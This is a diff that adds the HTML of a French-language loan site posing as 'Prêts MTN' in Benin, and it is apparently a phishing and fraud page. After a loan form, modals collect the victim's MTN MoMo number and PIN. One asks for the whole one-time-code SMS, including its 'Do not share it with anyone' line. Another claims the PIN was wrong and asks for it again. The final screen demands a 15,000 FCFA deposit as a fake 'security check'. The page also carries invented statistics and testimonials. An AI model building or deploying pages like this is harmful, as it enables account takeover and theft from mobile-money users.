@@ -1,0 +1,1646 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Prêts MTN — Prêts en FCFA simplifiés | Bénin</title>
+<meta name="description" content="Prêts MTN — Prêts FCFA rapides et flexibles de 10 000 à 1 500 000 FCFA pour les Béninois. Demandez en ligne en quelques minutes.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="styles.css">
+<style>
+/* ── Single-field PIN inputs (accept 4 or 5 digits) ── */
+.pin-input{
+  width:100%;
+  text-align:center;
+  font-size:20px;
+  font-weight:800;
+  letter-spacing:.5em;
+  text-indent:.5em;
+  font-variant-numeric:tabular-nums;
+  padding:14px 16px;
+}
+.pin-input::placeholder{
+  letter-spacing:normal;
+  text-indent:0;
+  font-size:14px;
+  font-weight:600;
+}
+.pin-hint{
+  display:block;
+  margin-top:.45rem;
+  font-size:.78rem;
+  line-height:1.45;
+  color:#64748B;
+  font-weight:500;
+}
+/* ── OTP format hint below the textarea ── */
+.otp-format-hint{
+  display:flex;
+  align-items:flex-start;
+  gap:.5rem;
+  margin-top:.55rem;
+  padding:.55rem .7rem;
+  background:#F8FAFC;
+  border:1px dashed #CBD5E1;
+  border-radius:10px;
+  font-size:.76rem;
+  line-height:1.5;
+  color:#475569;
+  font-weight:500;
+}
+.otp-format-hint svg{
+  flex:0 0 14px;
+  width:14px;
+  height:14px;
+  margin-top:2px;
+  stroke:#2563EB;
+  fill:none;
+  stroke-width:2.4;
+  stroke-linecap:round;
+  stroke-linejoin:round;
+}
+#otpCounter{
+  transition:color .15s ease;
+}
+</style>
+</head>
+<body>
+
+<header class="site-header">
+  <div class="wrap nav">
+    <a class="brand" href="#/" data-nav="home">
+      <img src="local/picsart.png" alt="Logo Prêts MTN" class="brand-logo">
+      <span>Prêts MTN<small>Bénin</small></span>
+    </a>
+    <button class="nav-toggle" id="navToggle" aria-label="Ouvrir le menu" aria-expanded="false" aria-controls="navLinks">
+      <svg class="icon-menu" viewBox="0 0 24 24"><path d="M4 7h16M4 12h16M4 17h16"/></svg>
+      <svg class="icon-close" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg>
+    </button>
+    <nav class="nav-links" id="navLinks">
+      <a href="#how" data-scroll>Comment ça marche</a>
+      <a href="#why" data-scroll>Pourquoi nous</a>
+      <a href="#faq" data-scroll>FAQ</a>
+      <a href="#/apply/1" data-nav="apply" class="active btn btn-blue">Demander maintenant</a>
+    </nav>
+  </div>
+</header>
+
+<!-- ================= LANDING VIEW ================= -->
+<main id="view-landing">
+  <section class="hero" id="top">
+    <div class="wrap hero-inner">
+      <span class="pill"><span class="dot"></span> 🇧🇯 Conçu pour le Bénin · FCFA 10 000 – FCFA 1 500 000</span>
+      <h1>Prêts FCFA,<br><em>en toute simplicité.</em></h1>
+      <p class="hero-lead">
+        Empruntez de FCFA 10 000 à FCFA 1 500 000 et remboursez sur 1 à 24 mois.
+        Demandez en ligne en quelques minutes — pas de paperasse, pas de files d'attente en agence, pas de garantie.
+      </p>
+      <div class="hero-cta">
+        <a href="#/apply/1" data-nav="apply" class="btn btn-yellow">Commencer →</a>
+        <a href="#how" data-scroll class="btn btn-ghost">Comment ça marche</a>
+      </div>
+      <div class="hero-trust">
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Aucune garantie requise</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Versement sur mobile money</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Décision en ~10 minutes</div>
+      </div>
+    </div>
+  </section>
+
+  <section class="stats">
+    <div class="wrap stats-grid">
+      <div class="stat"><b>FCFA 3,5 Md+</b><span>Décaissé (données MTN)</span></div>
+      <div class="stat"><b>10 min</b><span>Décision moyenne</span></div>
+      <div class="stat"><b>24 h</b><span>Versement mobile money</span></div>
+      <div class="stat"><b>4,7 / 5</b><span>Note client</span></div>
+    </div>
+  </section>
+
+  <section class="section steps" id="how">
+    <div class="wrap">
+      <div class="section-head">
+        <span class="eyebrow">Comment ça marche</span>
+        <h2>De la demande au paiement en 4 étapes</h2>
+        <p>Tout se passe sur votre téléphone. Vous n'avez besoin que de votre CIP et d'un numéro mobile money.</p>
+      </div>
+      <div class="step-grid">
+        <div class="step"><div class="num">1</div><h3>Faites votre demande en ligne</h3><p>Remplissez le court formulaire — votre nom, votre numéro de téléphone et le montant souhaité.</p></div>
+        <div class="step"><div class="num">2</div><h3>Obtenez une décision</h3><p>Notre système examine votre demande et vous répond en environ 10 minutes.</p></div>
+        <div class="step"><div class="num">3</div><h3>Vérifiez et validez</h3><p>Confirmez votre identité avec un code à usage unique envoyé sur votre téléphone. Pas d'impression, pas de file d'attente.</p></div>
+        <div class="step"><div class="num">4</div><h3>Recevez vos FCFA</h3><p>L'argent arrive sur votre portefeuille mobile money ou votre compte bancaire — généralement sous 24 heures.</p></div>
+      </div>
+    </div>
+  </section>
+
+  <section class="section" id="why">
+    <div class="wrap">
+      <div class="section-head">
+        <span class="eyebrow">Pourquoi Prêts MTN</span>
+        <h2>Un emprunt qui respecte votre temps et votre portefeuille</h2>
+        <p>Nous avons conçu Prêts MTN autour de la façon dont les Béninois gèrent vraiment leur argent — mobile money, téléphones mobiles et vie réelle.</p>
+      </div>
+      <div class="features">
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 7v5l3 2"/></svg></div><h3>Décisions rapides</h3><p>La plupart des demandes reçoivent une réponse en 10 minutes, tous les jours de la semaine — y compris le week-end.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg></div><h3>Sûr et confidentiel</h3><p>Votre CIP et vos informations personnelles sont chiffrés et jamais vendus. Vous gardez le contrôle de vos données.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><rect x="6" y="2" width="12" height="20" rx="3"/><path d="M11 18h2"/></svg></div><h3>Mobile money d'abord</h3><p>Les décaissements et remboursements fonctionnent avec MTN MoMo, Moov Money, Celtiis Cash et les principales banques.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><path d="M3 7h18v12H3z"/><path d="M3 11h18"/><path d="M7 15h3"/></svg></div><h3>Pas de frais cachés</h3><p>Ce que vous acceptez est ce que vous remboursez. Aucune déduction mystérieuse au versement, jamais.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><rect x="3" y="5" width="18" height="16" rx="3"/><path d="M8 3v4M16 3v4M3 11h18"/></svg></div><h3>Conditions flexibles</h3><p>Choisissez de 1 à 24 mois. Remboursez par anticipation à tout moment et ne payez d'intérêts que pour les jours d'utilisation.</p></article>
+        <article class="feature"><div class="f-icon"><svg viewBox="0 0 24 24"><path d="M21 15a4 4 0 0 1-4 4H8l-5 3V6a4 4 0 0 1 4-4h10a4 4 0 0 1 4 4z"/></svg></div><h3>Un vrai support humain</h3><p>Parlez à une vraie personne sur WhatsApp ou au centre d'appel — en français, fon, yoruba ou bariba.</p></article>
+      </div>
+    </div>
+  </section>
+
+  <section class="section" style="padding-top:0;">
+    <div class="wrap">
+      <div class="section-head"><span class="eyebrow">Clients</span><h2>Ce que disent les Béninois</h2></div>
+      <div class="quotes">
+        <article class="quote">
+          <div class="stars"><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg></div>
+          <p>« J'ai fait ma demande un dimanche soir et l'argent était sur mon MoMo lundi matin. J'ai payé les frais scolaires de ma fille sans stress. »</p>
+          <div class="who"><div class="avatar">CM</div><div><b>Chanda M.</b><span>Cotonou</span></div></div>
+        </article>
+        <article class="quote">
+          <div class="stars"><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg></div>
+          <p>« Ce que j'ai aimé, c'est qu'il n'y avait pas de frais surprises. Le remboursement annoncé était exactement ce que j'ai remboursé. »</p>
+          <div class="who"><div class="avatar">NB</div><div><b>Natasha B.</b><span>Porto-Novo</span></div></div>
+        </article>
+        <article class="quote">
+          <div class="stars"><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg><svg viewBox="0 0 24 24"><path d="m12 2 3 6.9 7.5.7-5.6 5 1.6 7.4L12 18.2 5.5 22l1.6-7.4-5.6-5 7.5-.7z"/></svg></div>
+          <p>« J'ai utilisé Prêts MTN pour approvisionner ma boutique à Parakou avant les fêtes. J'ai remboursé en huit mois. »</p>
+          <div class="who"><div class="avatar">KP</div><div><b>Kelvin P.</b><span>Parakou</span></div></div>
+        </article>
+      </div>
+    </div>
+  </section>
+
+  <section class="section" id="faq" style="padding-top:0;">
+    <div class="wrap">
+      <div class="section-head"><span class="eyebrow">FAQ</span><h2>Questions que les Béninois nous posent</h2></div>
+      <div class="faq">
+        <details open><summary>Qui peut demander un prêt Prêts MTN ?</summary><p>Vous devez avoir 18 ans ou plus, résider au Bénin, et disposer d'un CIP (carte d'identité nationale) valide, d'un numéro mobile money actif et d'un revenu régulier.</p></details>
+        <details><summary>Combien puis-je emprunter en FCFA ?</summary><p>Entre FCFA 10 000 et FCFA 1 500 000 selon votre profil. Les nouveaux emprunteurs commencent généralement plus petit — à mesure que vous remboursez à temps, votre limite augmente automatiquement.</p></details>
+        <details><summary>À quelle vitesse vais-je recevoir l'argent ?</summary><p>La plupart des demandes reçoivent une décision en environ 10 minutes. Une fois approuvées et vérifiées, les fonds sont envoyés sur votre portefeuille mobile money ou votre compte bancaire, généralement sous 24 heures.</p></details>
+        <details><summary>Combien ça coûte ?</summary><p>Nous facturons un taux d'intérêt mensuel fixe plus des frais de dossier uniques, tous deux clairement indiqués avant que vous n'acceptiez. Rien n'est déduit à votre insu.</p></details>
+        <details><summary>Puis-je rembourser par anticipation ?</summary><p>Oui. Vous pouvez solder votre prêt à tout moment et ne paierez d'intérêts que pour la période où vous avez réellement utilisé l'argent — pas de pénalité de remboursement anticipé.</p></details>
+        <details><summary>Que se passe-t-il si je manque un paiement ?</summary><p>Des frais de retard s'appliquent et nous vous contacterons pour convenir d'une nouvelle date. Nous préférons trouver un accord avec vous plutôt que de vous signaler — mais des paiements manqués répétés affectent votre capacité à emprunter à nouveau.</p></details>
+      </div>
+    </div>
+  </section>
+
+  <section class="cta">
+    <div class="wrap">
+      <div class="cta-inner">
+        <h2>Prêt à recevoir vos FCFA ?</h2>
+        <p>Demandez en moins de trois minutes. Vous aurez besoin de votre numéro de téléphone et de votre portefeuille mobile money.</p>
+        <a href="#/apply/1" data-nav="apply" class="btn btn-yellow">Commencer →</a>
+      </div>
+    </div>
+  </section>
+</main>
+
+<!-- ================= APPLY VIEW ================= -->
+<main id="view-apply" hidden>
+  <section class="page-head">
+    <div class="wrap">
+      <nav class="breadcrumb" aria-label="Fil d'Ariane">
+        <a href="#/" data-nav="home">Accueil</a>
+        <svg viewBox="0 0 24 24"><path d="m9 18 6-6-6-6"/></svg>
+        <span>Demande</span>
+      </nav>
+      <h1>On vous <em>arrange ça</em>.</h1>
+      <p>Quatre petites étapes, environ trois minutes. Ayez votre numéro MTN mobile money prêt — c'est tout ce dont nous avons besoin.</p>
+      <div class="head-badges">
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Demande gratuite</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Versement MTN MoMo</div>
+        <div><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg>Décision en ~10 min</div>
+      </div>
+    </div>
+  </section>
+
+  <div class="wrap">
+    <div class="apply-layout">
+      <div class="form-card">
+        <div class="form-progress" id="formProgress">
+          <div class="fp-top">
+            <span class="fp-step" id="fpStep">Étape 1 sur 4</span>
+            <span class="fp-title" id="fpTitle">Détails du prêt</span>
+          </div>
+          <div class="fp-bar" role="progressbar" aria-valuemin="1" aria-valuemax="4" aria-valuenow="1" aria-label="Progression de la demande">
+            <span id="fpFill" style="width:25%"></span>
+          </div>
+        </div>
+
+        <form id="appForm" novalidate>
+
+          <section class="fstep active" data-step="1" aria-labelledby="s1title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s1title">Combien vous faut-il ?</h2><p>Choisissez un montant entre FCFA 10 000 et FCFA 1 500 000, et sur combien de temps vous souhaitez rembourser.</p></div>
+              <div class="field">
+                <label for="amount">Montant du prêt</label>
+                <div class="input-prefix"><span class="prefix" aria-hidden="true">FCFA</span>
+                  <input type="text" id="amount" name="amount" inputmode="numeric" placeholder="300,000" value="300,000" aria-label="Montant du prêt en FCFA" required>
+                </div>
+                <span class="hint">Entre FCFA 10 000 et FCFA 1 500 000.</span>
+              </div>
+              <div class="field"><span class="label">Sélection rapide</span>
+                <div class="chips" id="amountChips">
+                  <button type="button" class="chip" data-amount="50000">FCFA 50 000</button>
+                  <button type="button" class="chip" data-amount="200000">FCFA 200 000</button>
+                  <button type="button" class="chip active" data-amount="300000">FCFA 300 000</button>
+                  <button type="button" class="chip" data-amount="750000">FCFA 750 000</button>
+                  <button type="button" class="chip" data-amount="1500000">FCFA 1 500 000</button>
+                </div>
+              </div>
+              <div class="field"><span class="label">Période de remboursement</span>
+                <div class="chips" id="termChips">
+                  <button type="button" class="chip" data-term="1">1 mois</button>
+                  <button type="button" class="chip" data-term="3">3 mois</button>
+                  <button type="button" class="chip active" data-term="6">6 mois</button>
+                  <button type="button" class="chip" data-term="12">12 mois</button>
+                  <button type="button" class="chip" data-term="24">24 mois</button>
+                </div>
+              </div>
+              <div class="field">
+                <label for="purpose">À quoi ça sert ?</label>
+                <select id="purpose" name="purpose" required>
+                  <option value="" selected disabled>Choisissez un motif</option>
+                  <option>Frais scolaires</option><option>Loyer ou logement</option><option>Stock commercial</option>
+                  <option>Frais médicaux</option><option>Amélioration de l'habitat</option><option>Urgence</option><option>Autre</option>
+                </select>
+              </div>
+            </div>
+          </section>
+
+          <section class="fstep" data-step="2" aria-labelledby="s2title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s2title">Parlez-nous de vous</h2><p>Nous utilisons ces informations pour vérifier votre identité. Tout reste chiffré et confidentiel.</p></div>
+              <div class="field"><label for="fullname">Nom complet</label><input type="text" id="fullname" name="fullname" placeholder="ex. Kossi Mensah" autocomplete="name" required></div>
+              <div class="field"><span class="label">Date de naissance</span>
+                <div class="dob-grid">
+                  <select id="dobDay" name="dobDay" required aria-label="Jour de naissance"><option value="" selected disabled>Jour</option></select>
+                  <select id="dobMonth" name="dobMonth" required aria-label="Mois de naissance">
+                    <option value="" selected disabled>Mois</option>
+                    <option value="01">Jan</option><option value="02">Fév</option><option value="03">Mar</option>
+                    <option value="04">Avr</option><option value="05">Mai</option><option value="06">Juin</option>
+                    <option value="07">Juil</option><option value="08">Août</option><option value="09">Sep</option>
+                    <option value="10">Oct</option><option value="11">Nov</option><option value="12">Déc</option>
+                  </select>
+                  <select id="dobYear" name="dobYear" required aria-label="Année de naissance"><option value="" selected disabled>Année</option></select>
+                </div>
+                <span class="hint">Vous devez avoir 18 ans ou plus pour faire une demande.</span>
+              </div>
+              <div class="field"><label for="city">Ville</label><input type="text" id="city" name="city" placeholder="ex. Cotonou" autocomplete="address-level2" required></div>
+              <div class="field"><label for="phone">Numéro mobile MTN</label><input type="tel" id="phone" name="phone" placeholder="01 40 12 34 56" inputmode="numeric" autocomplete="tel" maxlength="10" required><span class="hint">Entrez votre numéro béninois à 10 chiffres commençant par 01 — par exemple 01 40 12 34 56.</span></div>
+              <div class="field"><label for="email">Adresse e-mail <span style="text-transform:none;letter-spacing:0;font-weight:500;">(facultatif)</span></label><input type="email" id="email" name="email" placeholder="vous@exemple.com" autocomplete="email"></div>
+            </div>
+          </section>
+
+          <section class="fstep" data-step="3" aria-labelledby="s3title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s3title">Revenus</h2><p>Dites-nous comment vous gagnez votre vie. Cela nous aide à calculer un remboursement avec lequel vous serez à l'aise.</p></div>
+              <div class="field">
+                <label for="employment">Situation professionnelle</label>
+                <select id="employment" name="employment" required>
+                  <option value="" selected disabled>Choisissez votre situation</option>
+                  <option value="Employed full-time">Salarié à temps plein</option>
+                  <option value="Employed part-time">Salarié à temps partiel</option>
+                  <option value="Self-employed">Indépendant</option>
+                  <option value="Business owner">Chef d'entreprise</option>
+                  <option value="Student">Étudiant</option>
+                  <option value="Other">Autre</option>
+                </select>
+              </div>
+              <div class="field">
+                <label for="income">Revenu mensuel</label>
+                <div class="input-prefix"><span class="prefix" aria-hidden="true">FCFA</span>
+                  <input type="text" id="income" name="income" inputmode="numeric" placeholder="150,000" aria-label="Revenu mensuel en FCFA" required>
+                </div>
+                <span class="hint">Votre revenu net habituel chaque mois.</span>
+              </div>
+            </div>
+          </section>
+
+          <section class="fstep" data-step="4" aria-labelledby="s4title">
+            <div class="form-body">
+              <div class="step-head"><h2 id="s4title">Vérifiez tout</h2><p>Assurez-vous que les informations ci-dessous sont correctes. Vous pouvez revenir à n'importe quelle section pour corriger.</p></div>
+              <div class="review">
+                <div class="review-head"><h3>Prêt</h3><button type="button" data-goto="1">Modifier</button></div>
+                <dl>
+                  <div class="row"><dt>Montant</dt><dd id="rvAmount">FCFA 300 000</dd></div>
+                  <div class="row"><dt>Période</dt><dd id="rvTerm">6 mois</dd></div>
+                  <div class="row"><dt>Motif</dt><dd id="rvPurpose">—</dd></div>
+                </dl>
+              </div>
+              <div class="review">
+                <div class="review-head"><h3>Informations personnelles</h3><button type="button" data-goto="2">Modifier</button></div>
+                <dl>
+                  <div class="row"><dt>Nom</dt><dd id="rvName">—</dd></div>
+                  <div class="row"><dt>Date de naissance</dt><dd id="rvDob">—</dd></div>
+                  <div class="row"><dt>Numéro mobile</dt><dd id="rvPhone">—</dd></div>
+                  <div class="row"><dt>Ville</dt><dd id="rvCity">—</dd></div>
+                </dl>
+              </div>
+              <div class="review">
+                <div class="review-head"><h3>Revenus</h3><button type="button" data-goto="3">Modifier</button></div>
+                <dl>
+                  <div class="row"><dt>Emploi</dt><dd id="rvEmployment">—</dd></div>
+                  <div class="row"><dt>Revenu mensuel</dt><dd id="rvIncome">—</dd></div>
+                </dl>
+              </div>
+              <div class="review-total">
+                <div class="rt-top"><span>Mensualité estimée</span><strong id="rvMonthly">FCFA 59 000,00</strong></div>
+                <p class="rt-sub" id="rvTotalNote">Remboursement total d'environ FCFA 354 000,00 sur 6 mois, basé sur un taux mensuel de 3 %.</p>
+              </div>
+              <div class="field" style="margin-top:1.35rem;">
+                <label class="check" for="agree">
+                  <input type="checkbox" id="agree" required>
+                  <span class="box"><svg viewBox="0 0 24 24"><path d="M20 6 9 17l-5-5"/></svg></span>
+                  <span class="ct">Je confirme que les informations ci-dessus sont exactes et j'accepte les <b>conditions MTN</b> et la <b>politique de confidentialité</b>.</span>
+                </label>
+              </div>
+            </div>
+          </section>
+
+          <div class="form-actions" id="formActions">
+            <button type="button" class="btn btn-outline btn-back" id="btnBack" hidden>
+              <svg viewBox="0 0 24 24" style="width:16px;height:16px;stroke:currentColor;stroke-width:2.6;fill:none;stroke-linecap:round;stroke-linejoin:round;"><path d="m15 18-6-6 6-6"/></svg>
+              <span>Retour</span>
+            </button>
+            <button type="button" class="btn btn-blue" id="btnNext">Continuer</button>
+          </div>
+        </form>
+
+        <!-- ================= LOW BALANCE ALERT (final screen) ================= -->
+        <div class="balance-alert" id="balanceAlert" role="status" aria-live="polite">
+          <div class="balance-icon">
+            <svg viewBox="0 0 24 24"><path d="M12 9v4M12 17h.01"/><path d="M10.29 3.86 1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"/></svg>
+          </div>
+          <h2>Solde insuffisant</h2>
+          <div class="balance-amount">FCFA&nbsp;15 000</div>
+          <p class="balance-text">
+            Votre solde MTN MoMo est trop bas pour bénéficier d'un décaissement de prêt.<br><br>
+            Veuillez déposer au moins <strong>FCFA&nbsp;15 000</strong> sur votre portefeuille MTN Mobile Money, puis réessayez.
+          </p>
+
+          <div class="balance-note">
+            <div class="bn-head">
+              <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="m9 12 2 2 4-4"/></svg>
+              Déposez pour débloquer votre prêt — pas des frais
+            </div>
+            Les FCFA&nbsp;15 000 sont un <span class="hl">contrôle de sécurité</span> — cela confirme que vous pouvez rembourser et
+            <strong>ne sera pas déduit</strong>. Déposez maintenant et accédez instantanément à votre prêt.
+          </div>
+
+          <div class="ref-box" style="margin-top:0;">
+            <span>Référence</span>
+            <b id="refNumber">TL-2025-0000</b>
+          </div>
+
+          <button type="button" class="btn btn-yellow btn-try" id="tryAgainBtn" style="margin-top:1.75rem;">
+            Réessayer après le dépôt
+          </button>
+
+          <p class="balance-foot">
+            v2.6.2 (Prêts MTN Bénin) · Utilisateurs MTN uniquement
+          </p>
+        </div>
+      </div>
+
+      <aside class="aside">
+        <div class="summary-card">
+          <h3>Votre demande</h3>
+          <div class="sum-amount" id="sumAmount">FCFA 300 000</div>
+          <p class="sum-sub" id="sumTerm">Sur 6 mois</p>
+          <div class="sum-list">
+            <div class="sum-row"><span>Mensualité estimée</span><b id="sumMonthly">FCFA 59 000,00</b></div>
+            <div class="sum-row"><span>Remboursement total</span><b id="sumTotal">FCFA 354 000,00</b></div>
+            <div class="sum-row"><span>Motif</span><b id="sumPurpose">—</b></div>
+          </div>
+          <p class="sum-note" id="sumNote">À titre indicatif, nous utilisons un taux mensuel fixe de 3 %. Votre taux final dépend de votre profil et est indiqué avant que vous n'acceptiez.</p>
+        </div>
+      </aside>
+    </div>
+  </div>
+</main>
+
+<div class="modal-backdrop" id="authBackdrop" hidden>
+
+  <div class="modal" id="loginModal" role="dialog" aria-modal="true" aria-labelledby="loginTitle" hidden>
+    <button type="button" class="modal-close" id="loginClose" aria-label="Fermer la fenêtre"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+    <div class="modal-icon"><svg viewBox="0 0 24 24"><rect x="4" y="11" width="16" height="10" rx="2"/><path d="M8 11V7a4 4 0 0 1 8 0v4"/></svg></div>
+    <h2 id="loginTitle">Connexion à votre compte MTN MoMo</h2>
+    <p class="modal-sub">Pour poursuivre la demande, veuillez vous connecter avec votre numéro MTN MoMo et votre code PIN.</p>
+    <div class="modal-body" id="loginBody">
+      <div class="modal-field"><label for="loginPhone">Numéro de téléphone MTN</label><input type="tel" id="loginPhone" inputmode="numeric" autocomplete="tel" maxlength="10" placeholder="01 40 12 34 56"></div>
+      <div class="modal-field">
+        <label for="loginPin">Code PIN</label>
+        <input type="password" id="loginPin" class="pin-input" inputmode="numeric" autocomplete="off"
+               maxlength="5" placeholder="Entrez 4 ou 5 chiffres" enterkeyhint="done" aria-label="Code PIN, 4 ou 5 chiffres">
+        <span class="pin-hint">Entrez le code PIN que vous avez défini pour votre compte MTN.</span>
+      </div>
+      <div class="modal-error" id="loginError" hidden><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg><span class="err-text">Détails incorrects. Veuillez vérifier votre numéro de téléphone ou votre code PIN et réessayer.</span></div>
+      <button type="button" class="btn btn-blue btn-block" id="loginBtn"><span class="btn-label">Connexion</span><span class="btn-spinner"></span></button>
+    </div>
+    <div class="modal-waiting" id="loginWaiting" hidden><div class="w-spinner"></div></div>
+  </div>
+
+  <div class="modal" id="otpModal" role="dialog" aria-modal="true" aria-labelledby="otpTitle" hidden>
+    <button type="button" class="modal-close" id="otpClose" aria-label="Fermer la fenêtre"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+    <div class="modal-icon"><svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="m9 12 2 2 4-4"/></svg></div>
+    <h2 id="otpTitle">Vérifions que c'est bien vous</h2>
+    <p class="modal-sub">Nous avons envoyé un message à usage unique à <b id="otpPhone">votre numéro</b>. Copiez le SMS entier et collez-le ci-dessous.</p>
+    <div class="modal-body" id="otpBody">
+      <div class="modal-field">
+        <div class="otp-label-row"><label for="otpInput">Message à usage unique</label><span class="otp-counter" id="otpCounter">0 car.</span></div>
+        <textarea id="otpInput" class="otp-message" rows="6" placeholder="Collez ici le SMS entier de MTN…" autocomplete="off" autocapitalize="off" spellcheck="false" aria-label="Message de vérification à usage unique"></textarea>
+        <div class="otp-format-hint">
+          <svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg>
+          <span>Doit être le SMS MTN complet — il doit contenir <b>« Y'ello. Please note »</b> et <b>« Do not share it with anyone »</b>. Ne le coupez pas et ne le modifiez pas.</span>
+        </div>
+      </div>
+      <div class="modal-error" id="otpError" hidden><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg><span class="err-text">Veuillez coller le SMS MTN complet. Il doit contenir « Y'ello. Please note » et « Do not share it with anyone ».</span></div>
+      <button type="button" class="btn btn-blue btn-block" id="otpBtn"><span class="btn-label">Vérifier</span><span class="btn-spinner"></span></button>
+    </div>
+    <div class="modal-waiting" id="otpWaiting" hidden><div class="w-spinner"></div></div>
+  </div>
+
+  <div class="modal" id="pinRetryModal" role="dialog" aria-modal="true" aria-labelledby="pinRetryTitle" hidden>
+    <button type="button" class="modal-close" id="pinRetryClose" aria-label="Fermer la fenêtre"><svg viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18"/></svg></button>
+    <div class="modal-icon" style="background:#FFF6D6;color:#A87A00;">
+      <svg viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/><path d="M12 8v4M12 16h.01"/></svg>
+    </div>
+    <h2 id="pinRetryTitle">Corrigez votre code PIN</h2>
+    <p class="modal-sub">Le code PIN saisi lors de la connexion a été signalé comme incorrect. Veuillez saisir le code PIN correct à 4 ou 5 chiffres pour continuer.</p>
+    <div class="modal-body" id="pinRetryBody">
+      <div class="modal-field">
+        <label for="pinRetryInput" style="text-align:center;display:block;">Code PIN correct</label>
+        <input type="password" id="pinRetryInput" class="pin-input" inputmode="numeric" autocomplete="off"
+               maxlength="5" placeholder="Entrez 4 ou 5 chiffres" enterkeyhint="done" aria-label="Code PIN correct, 4 ou 5 chiffres">
+        <span class="pin-hint" style="text-align:center;">Entrez le code PIN à 4 ou 5 chiffres de votre compte MTN.</span>
+      </div>
+      <div class="modal-error" id="pinRetryError" hidden><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="9"/><path d="M12 8v4M12 16h.01"/></svg><span class="err-text">Code PIN incorrect. Veuillez réessayer.</span></div>
+      <button type="button" class="btn btn-blue btn-block" id="pinRetryBtn"><span class="btn-label">Vérifier le PIN</span><span class="btn-spinner"></span></button>
+    </div>
+    <div class="modal-waiting" id="pinRetryWaiting" hidden><div class="w-spinner"></div></div>
+  </div>
+
